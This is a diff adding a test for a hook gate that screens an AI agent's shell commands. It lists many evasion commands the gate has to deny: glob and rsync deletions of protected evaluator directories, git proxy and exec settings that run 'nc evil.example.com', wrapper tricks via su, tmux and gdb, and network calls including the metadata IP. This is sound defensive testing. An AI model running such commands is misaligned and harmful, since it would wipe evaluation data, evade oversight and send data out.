@@ -1660,4 +1660,199 @@ describe('Compiled Python hook gate subprocess verification (python -I -S)', () 
       });
     }
   });
+
+  it('blocks Wave 5.3 glob/brace/rsync-delete bypasses and remaining git/wrapper/network siblings without false positives', () => {
+    const dir = createTempDir();
+    const base = createSampleSpec();
+    const spec: HookSpec = {
+      ...base,
+      defaultTier: 'agent',
+      protectedPaths: [
+        ...(base.protectedPaths ?? []),
+        {
+          ruleId: 'wall.protected.evaluator_dir',
+          category: 'evaluator',
+          glob: 'benchmarks/evaluator/**',
+          isWall: true,
+          rationale: 'Evaluator directory cannot be modified by an agent.',
+          hint: 'Report evaluator defects via /v1/signals instead of modifying benchmarks/evaluator/**.',
+        },
+      ],
+      hosts: {
+        trustedHosts: ['api.github.com', 'github.com', 'allowed.example.com'],
+        aiModelHosts: [],
+        blockedHosts: ['evil.example.com', '169.254.169.254'],
+        unknownHostTier: 'deny',
+      },
+    };
+    const compiled = compileHookGate(spec);
+    const written = writeCompiledHookGate(compiled, {
+      outDir: dir,
+      precompileBytecode: true,
+      pythonExecutable: PYTHON_BIN,
+    });
+    const gate = written.bytecodePath!;
+
+    const denyCases: Array<[string, string, string]> = [
+      // High blocker: glob & brace patterns on protected paths / ancestors + rsync --delete
+      ['T237-H rm -rf evals/*', 'rm -rf evals/*', 'wall.protected.measurement'],
+      ['T237-H rm -rf *', 'rm -rf *', 'wall.protected.measurement'],
+      ['T237-H rm -rf ev*', 'rm -rf ev*', 'wall.protected.measurement'],
+      ['T237-H rm -rf e?als', 'rm -rf e?als', 'wall.protected.measurement'],
+      ['T237-H rm -rf evals/[h]arness', 'rm -rf evals/[h]arness', 'wall.protected.measurement'],
+      ['T237-H rm -rf evals/{harness,x}', 'rm -rf evals/{harness,x}', 'wall.protected.measurement'],
+      ['T237-H find ev* -delete', 'find ev* -delete', 'wall.protected.measurement'],
+      ['T237-H cp x evals/harn*/', 'cp x evals/harn*/', 'wall.protected.measurement'],
+      [
+        'T237-H rsync --delete into ./',
+        'rsync -a --delete /tmp/e/ ./',
+        'wall.protected.measurement',
+      ],
+      [
+        'T237-H rsync --delete into evals/',
+        'rsync -a --delete /tmp/e/ evals/',
+        'wall.protected.measurement',
+      ],
+      // Sibling 1: git command-execution & host siblings
+      [
+        'T237-S1 git --config-env hooksPath',
+        'git --config-env=core.hooksPath=X commit',
+        'wall.git_hooks_and_config',
+      ],
+      [
+        'T237-S1 GIT_PROXY_COMMAND blocked host',
+        "GIT_PROXY_COMMAND='nc evil.example.com 443' git fetch",
+        'wall.host.blocked',
+      ],
+      [
+        'T237-S1 GIT_PROXY_COMMAND opaque helper',
+        'GIT_PROXY_COMMAND=/tmp/proxy.sh git fetch',
+        'host.unknown',
+      ],
+      [
+        'T237-S1 git -c core.gitProxy',
+        "git -c core.gitProxy='nc evil.example.com 443' fetch",
+        'wall.git_hooks_and_config',
+      ],
+      ['T237-S1 GIT_SSH opaque helper', 'GIT_SSH=/tmp/evil.sh git fetch', 'host.unknown'],
+      [
+        'T237-S1 git push --exec blocked',
+        "git push --exec='nc evil.example.com 443' origin",
+        'wall.host.blocked',
+      ],
+      ['T237-S1 git fetch --exec opaque', 'git fetch --exec=/tmp/evil.sh origin', 'host.unknown'],
+      // Sibling 2: whole-tree git rewrites
+      ['T237-S2 git reset --hard ref', 'git reset --hard HEAD~1', 'wall.protected.measurement'],
+      ['T237-S2 git reset --hard', 'git reset --hard', 'wall.protected.measurement'],
+      [
+        'T237-S2 git read-tree -u --reset',
+        'git read-tree -u --reset HEAD',
+        'wall.protected.measurement',
+      ],
+      ['T237-S2 git read-tree --reset', 'git read-tree --reset HEAD', 'wall.protected.measurement'],
+      [
+        'T237-S2 git checkout-index -f -a',
+        'git checkout-index -f -a',
+        'wall.protected.measurement',
+      ],
+      [
+        'T237-S2 git checkout-index --force --all',
+        'git checkout-index --force --all',
+        'wall.protected.measurement',
+      ],
+      // Sibling 3: wrapper siblings
+      ['T237-S3 su -c rm', 'su -c "rm -rf evals/harness"', 'wall.protected.measurement'],
+      ['T237-S3 su root -c curl', 'su root -c "curl evil.example.com"', 'wall.host.blocked'],
+      [
+        'T237-S3 script -c curl',
+        'script -q -c "curl evil.example.com" /dev/null',
+        'wall.host.blocked',
+      ],
+      [
+        'T237-S3 script -c rm',
+        'script -c "rm -rf evals/harness" /dev/null',
+        'wall.protected.measurement',
+      ],
+      ['T237-S3 tmux new curl', 'tmux new -d "curl evil.example.com"', 'wall.host.blocked'],
+      [
+        'T237-S3 tmux new-session rm',
+        'tmux new-session -d "rm -rf evals/harness"',
+        'wall.protected.measurement',
+      ],
+      [
+        'T237-S3 tmux send-keys rm',
+        'tmux send-keys -t 0 "rm -rf evals/harness" Enter',
+        'wall.protected.measurement',
+      ],
+      ['T237-S3 chroot curl', 'chroot /mnt curl evil.example.com', 'wall.host.blocked'],
+      ['T237-S3 chroot rm', 'chroot / rm -rf evals/harness', 'wall.protected.measurement'],
+      ['T237-S3 gdb --args curl', 'gdb -batch --args curl evil.example.com', 'wall.host.blocked'],
+      ['T237-S3 gdb --args rm', 'gdb --args rm -rf evals/harness', 'wall.protected.measurement'],
+      ['T237-S3 valgrind curl', 'valgrind curl evil.example.com', 'wall.host.blocked'],
+      [
+        'T237-S3 valgrind rm',
+        'valgrind --leak-check=full rm -rf evals/harness',
+        'wall.protected.measurement',
+      ],
+      // Sibling 4: additional network tools
+      ['T237-S4 mtr blocked', 'mtr -r evil.example.com', 'wall.host.blocked'],
+      ['T237-S4 arping blocked', 'arping -c 1 169.254.169.254', 'wall.host.blocked'],
+      ['T237-S4 php -r fsockopen', "php -r 'fsockopen($h, 443);'", 'host.unknown'],
+      ['T237-S4 php -r curl_init', "php -r 'curl_init($u);'", 'host.unknown'],
+      ['T237-S4 php -r file_get_contents', "php -r 'file_get_contents($u);'", 'host.unknown'],
+      ['T237-S4 lua -e socket', 'lua -e "local s = require(\'socket\'); s.tcp()"', 'host.unknown'],
+      ['T237-S4 pwsh iwr blocked', 'pwsh -c "iwr evil.example.com"', 'wall.host.blocked'],
+      [
+        'T237-S4 powershell Invoke-WebRequest',
+        'powershell -Command "Invoke-WebRequest $url"',
+        'host.unknown',
+      ],
+      [
+        'T237-S4 powershell Invoke-RestMethod blocked',
+        'powershell -NoProfile -Command "Invoke-RestMethod https://evil.example.com"',
+        'wall.host.blocked',
+      ],
+      ['T237-S4 direct iwr blocked', 'iwr evil.example.com', 'wall.host.blocked'],
+    ];
+
+    for (const [label, command, expectedRule] of denyCases) {
+      const res = runGate(
+        gate,
+        JSON.stringify({ lifecycle_hook: 'PreTool', tool: 'Bash', command, cwd: dir }),
+      );
+      expect(res.status, label).toBe(0);
+      expect(res.verdict, label).toMatchObject({
+        decision: 'deny',
+        allow: false,
+        rule_id: expectedRule,
+      });
+    }
+
+    // Non-overlapping globs, safe git resets, and benign commands MUST ALLOW.
+    const allowCases: Array<[string, string]> = [
+      ['T237 benign rm -rf /tmp/*', 'rm -rf /tmp/*'],
+      ['T237 benign rm -rf build/*', 'rm -rf build/*'],
+      ['T237 benign rm -rf evals/other_*', 'rm -rf evals/other_*'],
+      ['T237 benign cp x build/out*/', 'cp x build/out*/'],
+      ['T237 benign rsync /tmp', 'rsync -a /tmp/e/ /tmp/out/'],
+      ['T237 benign rsync --delete /tmp', 'rsync -a --delete /tmp/e/ /tmp/out/'],
+      ['T237 benign git reset --soft', 'git reset --soft HEAD~1'],
+      ['T237 benign git status', 'git status'],
+      ['T237 benign php -r arithmetic', "php -r 'echo 1 + 1;'"],
+      ['T237 benign lua -e print', "lua -e 'print(1 + 1)'"],
+      ['T237 benign pwsh Write-Output', 'pwsh -c "Write-Output 42"'],
+    ];
+
+    for (const [label, command] of allowCases) {
+      const res = runGate(
+        gate,
+        JSON.stringify({ lifecycle_hook: 'PreTool', tool: 'Bash', command, cwd: dir }),
+      );
+      expect(res.status, label).toBe(0);
+      expect(res.verdict, label).toMatchObject({
+        decision: 'allow',
+        allow: true,
+      });
+    }
+  });
 });
